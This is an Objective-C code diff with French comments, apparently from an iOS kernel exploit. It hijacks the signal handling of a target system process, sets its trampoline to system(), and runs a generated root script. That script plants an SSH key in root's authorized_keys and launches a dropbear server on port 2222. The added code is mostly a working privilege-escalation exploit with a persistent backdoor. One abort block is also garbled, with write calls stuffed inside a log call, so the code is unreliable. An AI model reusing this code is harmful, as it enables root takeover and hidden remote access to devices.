@@ -2079,15 +2079,17 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S41 (v223) : auto-test corrige + les 32 dispositions de la cible =====
+        // ===== S42 (v224) : armement de la cible avec ce qui est mesure =====
         //
-        // v222 a mesure que ps_sigact[31] contient EXACTEMENT l'adresse de
-        // notre handler : la geometrie est bonne.  Mais le fil qu'il avait
-        // retenu avait le masque 0xfbfee027, qui BLOQUE SIGUSR2, et le bit
-        // du masque n'avait pas ete efface : aucun test de livraison n'est
-        // exploitable.  On arme donc le fil PRINCIPAL (le premier de la
-        // liste, dont le masque vaut 0), et on lit les 32 dispositions de la
-        // cible pour choisir un signal libre.
+        // v223 a mesure dans NOTRE processus :
+        //   * ps_sigact == l'adresse de notre handler (geometrie bonne) ;
+        //   * uu_siglist |= bit + AST (thread+0x434) |= 0x80 -> le handler
+        //     TOURNE (hits 0->1).  Sans l'AST, rien n'est livre ;
+        //   * le trampoline fait `mov x8, x0` puis `blr x8` : a l'entree,
+        //     x0 = ps_sigact.  ps_trampact = system + ps_sigact = chaine
+        //     donnent donc system(chaine) ;
+        //   * notifyd : libres = 2..12, 14..27, 29 ; occupes = 1, 13, 28,
+        //     30, 31.  On arme SIGINFO (29), pas SIGUSR2.
         {
             int (^sR)(uint64_t, void *, size_t) = ^int(uint64_t a, void *o,
                                                         size_t n) {
@@ -2107,266 +2109,348 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 return KRWStatusPrimitiveFailed;
             };
 
-            const uint32_t bit31 = 1U << 30;          // signal 31 = SIGUSR2
-            const uint64_t bit31w = ((uint64_t)bit31) << 32;
-            const uint64_t astBSD = 0x80ULL;         // le fork, meme build
-            int s41 = 0;
+            const int sig = 29;                      // SIGINFO, libre
+            const uint32_t bit = 1U << (sig - 1);
+            const uint64_t bitw = ((uint64_t)bit) << 32;
+            const uint64_t astBSD = 0x80ULL;         // mesure v223
+            int s42 = 0;
 
-            // ---------- 0) handler + temoin ----------
-            signal(SIGUSR2, v222Handler);
-            int h0 = v222Hits;
-            int krc0 = pthread_kill(pthread_self(), SIGUSR2);
-            usleep(400000);
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S41_V0 pthread_kill=%d hits=%d->%d arg0=%#llx", krc0,
-                h0, v222Hits, v222Arg0]];
+            // ---------- 0) le script ----------
+            NSString *proofPath =
+                [NSTemporaryDirectory() stringByAppendingPathComponent:@"r"];
+            NSString *bundlePath = [[NSBundle mainBundle] bundlePath];
+            NSString *dropbearPath = [bundlePath
+                stringByAppendingPathComponent:@"dropbear"];
+            NSString *dropbearKeyPath = [bundlePath
+                stringByAppendingPathComponent:@"dropbearkey"];
+            const char *pubEnv = getenv("KRW_PUBKEY");
+            NSString *pubKey = pubEnv && pubEnv[0]
+                ? [NSString stringWithUTF8String:pubEnv]
+                : @"ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIPc09Et7glzL/oEbJ2JNmqCNTkpXwQidbjcB9TlpABlA terminus-root";
+            [[NSFileManager defaultManager] removeItemAtPath:proofPath
+                                                      error:nil];
+            NSMutableString *script = [NSMutableString string];
+            [script appendString:@"#!/bin/sh\n"];
+            [script appendFormat:@"P=%@\n", proofPath];
+            [script appendFormat:@"DB=%@\n", dropbearPath];
+            [script appendFormat:@"DBK=%@\n", dropbearKeyPath];
+            [script appendString:@"{\n"];
+            [script appendString:@"  echo '=== TERMINUS ROOT ==='\n"];
+            [script appendString:@"  id\n"];
+            [script appendString:
+                @"  echo \"uid=$(id -u) pid=$$\"\n"];
+            [script appendString:@"  ls -la /private/var/root 2>&1 | head -20\n"];
+            [script appendString:@"} > \"$P\" 2>&1\n"];
+            [script appendString:@"mkdir -p /private/var/root/.ssh\n"];
+            [script appendString:@"chmod 700 /private/var/root/.ssh\n"];
+            [script appendString:
+                @"cat > /private/var/root/.ssh/authorized_keys <<'TERMKEY'\n"];
+            [script appendFormat:@"%@\n", pubKey];
+            [script appendString:@"TERMKEY\n"];
+            [script appendString:
+                @"chmod 600 /private/var/root/.ssh/authorized_keys\n"];
+            [script appendString:@"echo 'authorized_keys pose' >> \"$P\"\n"];
+            [script appendString:@"if [ -x \"$DB\" ]; then\n"];
+            [script appendString:@"  if [ -x \"$DBK\" ]; then\n"];
+            [script appendString:
+                @"    \"$DBK\" -t rsa -f /private/var/tmp/terminus_host_rsa "
+                @"> /private/var/tmp/terminus_key.log 2>&1\n"];
+            [script appendString:
+                @"    \"$DBK\" -t ed25519 "
+                @"-f /private/var/tmp/terminus_host_ed25519 "
+                @">> /private/var/tmp/terminus_key.log 2>&1\n"];
+            [script appendString:
+                @"    nohup \"$DB\" -F -E "
+                @"-r /private/var/tmp/terminus_host_rsa "
+                @"-r /private/var/tmp/terminus_host_ed25519 -p 2222 "
+                @"> /private/var/tmp/terminus_dropbear.log 2>&1 &\n"];
+            [script appendString:@"  else\n"];
+            [script appendString:
+                @"    nohup \"$DB\" -F -E -R -p 2222 "
+                @"> /private/var/tmp/terminus_dropbear.log 2>&1 &\n"];
+            [script appendString:@"  fi\n"];
+            [script appendString:@"  echo \"dropbear lance pid=$!\" >> \"$P\"\n"];
+            [script appendString:@"else\n"];
+            [script appendString:@"  echo 'dropbear ABSENT' >> \"$P\"\n"];
+            [script appendString:@"fi\n"];
+            [script appendString:@"sleep 3\n"];
+            [script appendString:
+                @"cat /private/var/tmp/terminus_dropbear.log >> \"$P\" 2>&1\n"];
 
-            // ---------- 1) notre geometrie ----------
-            uint64_t myAct = 0, myTramp = 0;
-            sR(p + 0x190 + 31 * 8, &myAct, 8);
-            sR(p + 0x190 + 0x100 + 31 * 8, &myTramp, 8);
-            s41 += 2;
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S41_GEOM act=%#llx tramp=%#llx handler=%#llx "
-                @"actEgal=%d ops=%d", myAct, myTramp,
-                (uint64_t)(uintptr_t)v222Handler,
-                (myAct == (uint64_t)(uintptr_t)v222Handler) ? 1 : 0, s41]];
-
-            // ---------- 2) le code du trampoline (128 octets) ----------
-            {
-                uint32_t tw[32];
-                memset(tw, 0, sizeof(tw));
-                vm_size_t got = 0;
-                if (myTramp > 0x1000 &&
-                    vm_read_overwrite(mach_task_self(),
-                        (vm_address_t)(myTramp & 0x7fffffffffULL), 128,
-                        (vm_offset_t)tw, &got) == KERN_SUCCESS) {
-                    for (int blk = 0; blk < 4; blk++) {
-                        [self writeRunLog:[NSString stringWithFormat:
-                            @"S41_TRAMP +%02x %08x %08x %08x %08x %08x "
-                            @"%08x %08x %08x", blk * 32,
-                            tw[blk * 8 + 0], tw[blk * 8 + 1],
-                            tw[blk * 8 + 2], tw[blk * 8 + 3],
-                            tw[blk * 8 + 4], tw[blk * 8 + 5],
-                            tw[blk * 8 + 6], tw[blk * 8 + 7]]];
-                    }
-                } else {
-                    [self writeRunLog:@"S41_TRAMP illisible"];
-                }
+            // chemin court d'abord : /private/var/tmp/T (19 octets, 3 qwords)
+            NSString *shortPath = @"/private/var/tmp/T";
+            NSString *longPath =
+                [NSTemporaryDirectory() stringByAppendingPathComponent:@"x"];
+            NSString *cmdPath = shortPath;
+            NSError *werr = nil;
+            BOOL wShort = [script writeToFile:shortPath atomically:YES
+                                      encoding:NSUTF8StringEncoding
+                                         error:&werr];
+            if (wShort) {
+                chmod(shortPath.fileSystemRepresentation, 0755);
+            } else {
+                cmdPath = longPath;
+                [script writeToFile:longPath atomically:YES
+                          encoding:NSUTF8StringEncoding error:nil];
+                chmod(longPath.fileSystemRepresentation, 0755);
             }
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S42_SCRIPT court=%d chemin=%@ octets=%lu err=%@",
+                wShort ? 1 : 0, cmdPath, (unsigned long)script.length,
+                werr.localizedDescription ?: @"-"];
 
-            // ---------- 3) le fil principal ----------
-            uint64_t mU = 0, mTh = 0;
-            {
+            // ---------- 1) la cible ----------
+            const char *pidEnv = getenv("KRW_TARGET_PID");
+            int tpid = pidEnv ? atoi(pidEnv) : 110;
+            uint64_t dc = 0, dt = 0, dp = 0, dth = 0, dtro = 0, dcred = 0;
+            BOOL ok = [self chainResolveFull:tpid c:&dc t:&dt p:&dp
+                                       thread:&dth tro:&dtro
+                                   credential:&dcred];
+            s42 += 6;
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S42_TGT pid=%d ok=%d proc=%#llx sig=%d ops=%d", tpid,
+                ok, dp, sig, s42]];
+
+            // ---------- 2) le fil eligible ----------
+            // Deux operations par fil : le pointeur d'etat + l'etat du fil
+            // (un kreadbuf de 0x100 octets a th+0x108), puis le siglist et
+            // le lien de liste (un kreadbuf de 0x40 octets a u+0xf0).
+            uint64_t bU = 0, bTh = 0, bSaved = 0, bNeon = 0, bSp = 0;
+            uint32_t bState = 0;
+            int nThreads = 0;
+            if (ok && dp && safe(dp)) {
                 uint64_t headRaw = 0;
-                if (sR(p + uhead, &headRaw, 8) == KRWStatusOK) {
-                    s41++;
+                if (sR(dp + uhead, &headRaw, 8) == KRWStatusOK) {
+                    s42++;
                     uint64_t u = dec39(headRaw);
-                    uint64_t blk[8];
-                    memset(blk, 0, sizeof(blk));
-                    if (safe(u) && u != 0 &&
-                        sR(u + 0xf0, blk, sizeof(blk)) == KRWStatusOK) {
-                        s41++;
-                        mU = u;
-                        mTh = u - 0x5d0;
+                    uint64_t first = u;
+                    for (int n = 0; n < 6; n++) {
+                        if (!safe(u) || u == 0) break;
+                        uint64_t th = u - 0x5d0;
+                        uint64_t blkT[32];
+                        memset(blkT, 0, sizeof(blkT));
+                        if (sR(th + 0x108, blkT, sizeof(blkT)) !=
+                            KRWStatusOK) {
+                            break;
+                        }
+                        s42++;
+                        uint64_t sv = dec39(blkT[0]);
+                        uint32_t st = (uint32_t)(blkT[29] & 0xffffffffULL);
+                        uint64_t blkU[8];
+                        memset(blkU, 0, sizeof(blkU));
+                        if (sR(u + 0xf0, blkU, sizeof(blkU)) !=
+                            KRWStatusOK) {
+                            break;
+                        }
+                        s42++;
+                        uint32_t sl = (uint32_t)((blkU[0] >> 32) &
+                                                 0xffffffffULL);
+                        uint64_t nx = dec39(blkU[5]);
+                        nThreads++;
                         [self writeRunLog:[NSString stringWithFormat:
-                            @"S41_MAIN u=%#llx th=%#llx siglist=%#x "
-                            @"sigmask=%#x ops=%d", mU, mTh,
-                            (uint32_t)((blk[0] >> 32) & 0xffffffffULL),
-                            (uint32_t)((blk[1] >> 32) & 0xffffffffULL),
-                            s41]];
-                    }
-                }
-            }
-
-            // ---------- 4) V1 : uu_siglist seul ----------
-            int winner = 0;
-            if (mU != 0) {
-                uint64_t blk[8];
-                memset(blk, 0, sizeof(blk));
-                sR(mU + 0xf0, blk, sizeof(blk));
-                s41++;
-                // le bit du masque : on l'efface par securite (le fork le fait)
-                if ((((blk[1] >> 32) & 0xffffffffULL) & bit31) != 0) {
-                    sW(mU + 0xf8, blk[1] & ~bit31w);
-                    s41++;
-                }
-                int h1 = v222Hits;
-                int w1 = sW(mU + 0xf0, blk[0] | bit31w);
-                s41++;
-                usleep(1200000);
-                sR(mU + 0xf0, blk, sizeof(blk));
-                s41++;
-                uint32_t sl1 = (uint32_t)((blk[0] >> 32) & 0xffffffffULL);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S41_V1 ecrit=%d hits=%d->%d siglist=%#x ops=%d",
-                    w1, h1, v222Hits, sl1, s41]];
-                if (v222Hits > h1) {
-                    winner = 1;
-                } else if ((sl1 & bit31) != 0) {
-                    sW(mU + 0xf0, blk[0] & ~bit31w);
-                    s41++;
-                }
-            }
-
-            // ---------- 5) V2 : uu_siglist + AST_BSD ----------
-            if (mU != 0 && winner == 0) {
-                uint64_t blk[8];
-                uint64_t ast = 0;
-                memset(blk, 0, sizeof(blk));
-                sR(mU + 0xf0, blk, sizeof(blk));
-                sR(mTh + 0x430, &ast, 8);
-                s41 += 2;
-                int h2 = v222Hits;
-                int w2 = sW(mU + 0xf0, blk[0] | bit31w);
-                int a2 = sW(mTh + 0x430, ast | (astBSD << 32));
-                s41 += 2;
-                usleep(1200000);
-                sR(mU + 0xf0, blk, sizeof(blk));
-                s41++;
-                uint32_t sl2 = (uint32_t)((blk[0] >> 32) & 0xffffffffULL);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S41_V2 sig=%d ast=%d avant=%#llx hits=%d->%d "
-                    @"siglist=%#x ops=%d", w2, a2, ast, h2, v222Hits,
-                    sl2, s41]];
-                if (v222Hits > h2) {
-                    winner = 2;
-                } else if ((sl2 & bit31) != 0) {
-                    sW(mU + 0xf0, blk[0] & ~bit31w);
-                    s41++;
-                }
-            }
-
-            q40 = krw_transport_quiesce(3000);
-
-            // ---------- 6) la cible : ses 32 dispositions ----------
-            {
-                const char *pidEnv2 = getenv("KRW_TARGET_PID");
-                int tpid = pidEnv2 ? atoi(pidEnv2) : 110;
-                uint64_t dc2 = 0, dt2 = 0, dp2 = 0, dth2 = 0, dtro2 = 0;
-                uint64_t dcr2 = 0;
-                BOOL ok2 = [self chainResolveFull:tpid c:&dc2 t:&dt2 p:&dp2
-                                            thread:&dth2 tro:&dtro2
-                                        credential:&dcr2];
-                s41 += 6;
-                if (ok2 && dp2 && safe(dp2)) {
-                    uint64_t acts[32];
-                    uint64_t tramps[32];
-                    memset(acts, 0, sizeof(acts));
-                    memset(tramps, 0, sizeof(tramps));
-                    sR(dp2 + 0x190, acts, sizeof(acts));
-                    sR(dp2 + 0x190 + 0x100, tramps, sizeof(tramps));
-                    s41 += 2;
-                    NSMutableString *freeS = [NSMutableString string];
-                    NSMutableString *ownS = [NSMutableString string];
-                    for (int sig = 1; sig < 32; sig++) {
-                        if (acts[sig] == 0 && tramps[sig] == 0) {
-                            [freeS appendFormat:@"%d ", sig];
-                        } else {
-                            [ownS appendFormat:@"%d ", sig];
+                            @"S42_THR n=%d u=%#llx th=%#llx etat=%#x "
+                            @"siglist=%#x saved=%#llx ops=%d", n, u, th,
+                            st, sl, sv, s42]];
+                        if (bU == 0 && (st & 0xff) == 0x1 && sl == 0 &&
+                            safe(sv)) {
+                            bU = u;
+                            bTh = th;
+                            bSaved = sv;
+                            bState = st;
+                            break;   // arret au premier fil eligible
                         }
-                    }
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S41_TGT pid=%d proc=%#llx libres=[%@] "
-                        @"occpees=[%@] ops=%d", tpid, dp2, freeS, ownS,
-                        s41]];
-                    uint64_t tm[4];
-                    memset(tm, 0, sizeof(tm));
-                    sR(dp2 + 0x540, tm, sizeof(tm));
-                    uint64_t ss[4];
-                    memset(ss, 0, sizeof(ss));
-                    sR(dp2 + 0x190 + 0x280, ss, sizeof(ss));
-                    s41 += 2;
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S41_TGT_MASQ q540=%#llx q548=%#llx q550=%#llx "
-                        @"q558=%#llx sigonstack=%#llx siginfo=%#llx "
-                        @"ops=%d", tm[0], tm[1], tm[2], tm[3], ss[0],
-                        ss[2], s41]];
-                    uint64_t head2 = 0;
-                    if (sR(dp2 + uhead, &head2, 8) == KRWStatusOK) {
-                        s41++;
-                        uint64_t u2 = dec39(head2);
-                        if (safe(u2) && u2 != 0) {
-                            uint64_t blkT[8];
-                            memset(blkT, 0, sizeof(blkT));
-                            sR(u2 + 0xf0, blkT, sizeof(blkT));
-                            s41++;
-                            [self writeRunLog:[NSString stringWithFormat:
-                                @"S41_TGT_UTH u=%#llx siglist=%#x "
-                                @"sigmask=%#x ops=%d", u2,
-                                (uint32_t)((blkT[0] >> 32) &
-                                           0xffffffffULL),
-                                (uint32_t)((blkT[1] >> 32) &
-                                           0xffffffffULL), s41]];
+                        if (nx == 0 || nx == u || nx == first ||
+                            !safe(nx)) {
+                            break;
                         }
+                        u = nx;
                     }
-                } else {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S41_TGT pid=%d non resolu ok=%d proc=%#llx "
-                        @"ops=%d", tpid, ok2, dp2, s41]];
                 }
             }
-
-            q40 = krw_transport_quiesce(3000);
-
-            // ---------- 7) la sonde : x0 a l'entree du trampoline ----------
-            if (mU != 0 && winner != 0) {
-                v222ProbeFd = open(
-                    [[self runLogPath] fileSystemRepresentation],
-                    O_WRONLY | O_APPEND);
-                int wp = sW(p + 0x190 + 0x100 + 31 * 8,
-                            (uint64_t)(uintptr_t)v222Probe);
-                int wa = sW(p + 0x190 + 31 * 8,
-                            (uint64_t)(uintptr_t)v222Marker);
-                s41 += 2;
-                uint64_t act1 = 0, tramp1 = 0;
-                sR(p + 0x190 + 31 * 8, &act1, 8);
-                sR(p + 0x190 + 0x100 + 31 * 8, &tramp1, 8);
-                s41 += 2;
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S41_PROBE_E tramp=%d act=%d relu tramp=%#llx "
-                    @"act=%#llx ops=%d", wp, wa, tramp1, act1, s41]];
-                uint64_t blkP[8];
-                memset(blkP, 0, sizeof(blkP));
-                sR(mU + 0xf0, blkP, sizeof(blkP));
-                s41++;
-                int hp = v222ProbeHits;
-                sW(mU + 0xf0, blkP[0] | bit31w);
-                s41++;
-                if (winner == 2) {
-                    uint64_t astP = 0;
-                    sR(mTh + 0x430, &astP, 8);
-                    s41++;
-                    sW(mTh + 0x430, astP | (astBSD << 32));
-                    s41++;
-                }
-                [self writeRunLog:@"S41_PROBE_GO (la sonde ecrit sa propre "
-                    @"ligne S41_PROBE_HIT ; si elle est absente, le "
-                    @"processus est mort)"];
-                usleep(2500000);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S41_PROBE hits=%d->%d x0=%#llx lr=%#llx "
-                    @"marqueur=%#llx x0EgalMarqueur=%d", hp,
-                    v222ProbeHits, v222ProbeArg0, v222ProbeRet,
-                    (uint64_t)(uintptr_t)v222Marker,
-                    (v222ProbeArg0 ==
-                     (uint64_t)(uintptr_t)v222Marker) ? 1 : 0]];
-                sW(p + 0x190 + 0x100 + 31 * 8, myTramp);
-                sW(p + 0x190 + 31 * 8, myAct);
-                s41 += 2;
-                uint64_t act2 = 0, tramp2 = 0;
-                sR(p + 0x190 + 31 * 8, &act2, 8);
-                sR(p + 0x190 + 0x100 + 31 * 8, &tramp2, 8);
-                s41 += 2;
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S41_PROBE_R restaure tramp=%#llx act=%#llx "
-                    @"(origine tramp=%#llx act=%#llx) ops=%d", tramp2,
-                    act2, myTramp, myAct, s41]];
-            }
-
             [self writeRunLog:[NSString stringWithFormat:
-                @"S41_RESULT ops=%d budget=%d winner=%d quiesce=%d",
-                s41, B1B_BUDGET, winner, q40]];
+                @"S42_ENUM fils=%d retenu=%d u=%#llx ops=%d", nThreads,
+                (bU != 0) ? 1 : 0, bU, s42]];
+
+            // ---------- 3) le cadre ----------
+            BOOL canInject = NO;
+            uint64_t frameSP = 0, payloadAddr = 0;
+            if (bU != 0) {
+                sR(bSaved + 0x100, &bSp, 8);
+                sR(bTh + 0x118, &bNeon, 8);
+                s42 += 2;
+                bSp &= 0x7fffffffffULL;
+                bNeon = dec39(bNeon);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_CADRE sp=%#llx neon=%#llx etat=%#x ops=%d",
+                    bSp, bNeon, bState, s42]];
+                if (safe(bNeon) && (bNeon & 0xf) == 0 && bSp > 0x10000) {
+                    frameSP = (bSp - 0x3d0 - 0x80) & ~0xfULL;
+                    payloadAddr = frameSP + 0x1c0;
+                    canInject = YES;
+                } else {
+                    [self writeRunLog:@"S42_REJET cadre invalide"];
+                }
+            }
+
+            // ---------- 4) l'armement ----------
+            // L'ordre compte : les champs d'abord, la charge utile ensuite,
+            // le siglist et l'AST en dernier (la livraison ne part qu'au
+            // reveil, donc rien n'est declenche avant la fin).
+            uint64_t actAddr = dp + 0x190 + (uint64_t)sig * 8;
+            uint64_t trampAddr = dp + 0x190 + 0x100 + (uint64_t)sig * 8;
+            void *sy = dlsym(RTLD_DEFAULT, "system");
+            uint64_t systemAddr =
+                ((uint64_t)(uintptr_t)sy) & 0x7fffffffffULL;
+            q40 = krw_transport_quiesce(3000);
+            if (canInject) {
+                // controle de vitalite (le fork) : le pointeur d'etat
+                // sauvegarde doit etre toujours le meme
+                uint64_t svNow = 0;
+                sR(bTh + 0x108, &svNow, 8);
+                s42++;
+                if (dec39(svNow) != bSaved) {
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S42_VIVANT non (saved=%#llx maintenant=%#llx) "
+                        @"-> abandon", bSaved, dec39(svNow)]];
+                    canInject = NO;
+                }
+            }
+            if (canInject) {
+                int wTramp = sW(trampAddr, systemAddr);
+                int wAct = sW(actAddr, payloadAddr);
+                s42 += 2;
+                // le bit du masque du fil : on l'efface (le fork le fait)
+                uint64_t blkM[8];
+                memset(blkM, 0, sizeof(blkM));
+                sR(bU + 0xf0, blkM, sizeof(blkM));
+                s42++;
+                if ((((blkM[1] >> 32) & 0xffffffffULL) & bit) != 0) {
+                    sW(bU + 0xf8, blkM[1] & ~bitw);
+                    s42++;
+                }
+                // la charge utile, dans l'etat NEON sauvegarde : le noyau la
+                // recopie dans le cadre a la livraison (mctx.ns + 16)
+                const char *cmd = cmdPath.fileSystemRepresentation;
+                size_t cmdLen = strlen(cmd);
+                int nq = (int)((cmdLen + 1 + 7) / 8);
+                if (nq > 25) nq = 25;
+                uint64_t payload[25];
+                memset(payload, 0, sizeof(payload));
+                memcpy(payload, cmd, cmdLen);
+                int nW = 0;
+                for (int k = 0; k < nq; k++) {
+                    if (sW(bNeon + 16 + (uint64_t)k * 8, payload[k]) ==
+                        KRWStatusOK) {
+                        nW++;
+                    }
+                    s42++;
+                }
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_PAYLOAD ecrits=%d/%d charge=%#llx system=%#llx "
+                    @"tramp=%d act=%d ops=%d", nW, nq, payloadAddr,
+                    systemAddr, wTramp, wAct, s42]];
+                if (nW < nq || wTramp != KRWStatusOK ||
+                    wAct != KRWStatusOK) {
+                    [self writeRunLog:
+                    sW(actAddr, 0);
+                    sW(trampAddr, 0);
+                    s42 += 2;
+                        @"S42_ABORT armement incomplet -> rien n'est arme"];
+                    canInject = NO;
+                }
+            }
+            if (canInject) {
+                // le declencheur : le bit en attente ET l'AST_BSD
+                uint64_t blkS[8];
+                uint64_t ast = 0;
+                memset(blkS, 0, sizeof(blkS));
+                sR(bU + 0xf0, blkS, sizeof(blkS));
+                sR(bTh + 0x430, &ast, 8);
+                s42 += 2;
+                int wSig = sW(bU + 0xf0, blkS[0] | bitw);
+                int wAst = sW(bTh + 0x430, ast | (astBSD << 32));
+                s42 += 2;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_ARME sig=%d ast=%d astAvant=%#llx ops=%d",
+                    wSig, wAst, ast, s42]];
+                if (wSig != KRWStatusOK || wAst != KRWStatusOK) {
+                    canInject = NO;
+                }
+            }
+
+            // ---------- 5) le reveil ----------
+            static const char *const wakeNames[] = {
+                "com.apple.system.powerstate",
+                "com.apple.system.lowpowermode",
+                "com.apple.iokit.hid.displayStatus",
+                "com.apple.system.clock_set",
+                "com.apple.system.timezone",
+                "com.apple.system.config.network_change",
+                "com.apple.Terminus.wake",
+            };
+            const unsigned wakeCount =
+                sizeof(wakeNames) / sizeof(wakeNames[0]);
+            unsigned wakeIndex = 0, wakePosts = 0;
+            int delivered = 0;
+            CFAbsoluteTime tWake = CFAbsoluteTimeGetCurrent();
+            int nextPoll = 0;
+            while (canInject &&
+                   CFAbsoluteTimeGetCurrent() - tWake < 45.0) {
+                notify_post(wakeNames[wakeIndex++ % wakeCount]);
+                wakePosts++;
+                usleep(250000);
+                double elapsed = CFAbsoluteTimeGetCurrent() - tWake;
+                if (elapsed < (nextPoll + 1) * 5.0) continue;
+                nextPoll++;
+                uint64_t chk = 0;
+                uint32_t sl = 0;
+                int livre = 0;
+                if (safe(bU + 0xf0) &&
+                    sR(bU + 0xf0, &chk, sizeof(chk)) == KRWStatusOK) {
+                    s42++;
+                    sl = (uint32_t)((chk >> 32) & 0xffffffffULL);
+                    livre = (sl & bit) ? 0 : 1;
+                }
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_WAIT t=%.0f s posts=%u siglist=%#x livre=%d "
+                    @"ops=%d", elapsed, wakePosts, sl, livre, s42]];
+                if (livre) { delivered = 1; break; }
+            }
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S42_WAKE_FIN posts=%u livre=%d", wakePosts, delivered]];
+            usleep(5000000);
+
+            // ---------- 6) la preuve ----------
+            {
+                int ex = access(
+                    cmdPath.fileSystemRepresentation, F_OK);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_SCRIPT_PRESENT present=%d errno=%d",
+                    (ex == 0) ? 1 : 0, errno]];
+            }
+            NSString *content = [NSString stringWithContentsOfFile:proofPath
+                                                       encoding:NSUTF8StringEncoding
+                                                          error:nil];
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S42_PROOF present=%d contenu=%@", content ? 1 : 0,
+                content ?: @"(absent)"]];
+            {
+                int s = socket(AF_INET, SOCK_STREAM, 0);
+                struct sockaddr_in sa;
+                memset(&sa, 0, sizeof(sa));
+                sa.sin_len = sizeof(sa);
+                sa.sin_family = AF_INET;
+                sa.sin_port = htons(2222);
+                sa.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+                int c = (s >= 0)
+                    ? connect(s, (struct sockaddr *)&sa, sizeof(sa)) : -1;
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S42_PORT2222 rc=%d errno=%d", c, errno]];
+                if (s >= 0) close(s);
+            }
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S42_RESULT ops=%d budget=%d livre=%d", s42,
+                B1B_BUDGET, delivered]];
         }
 
         // ===== S39 (v221): mesure de l'offset de ps_trampact sur notre appareil =====
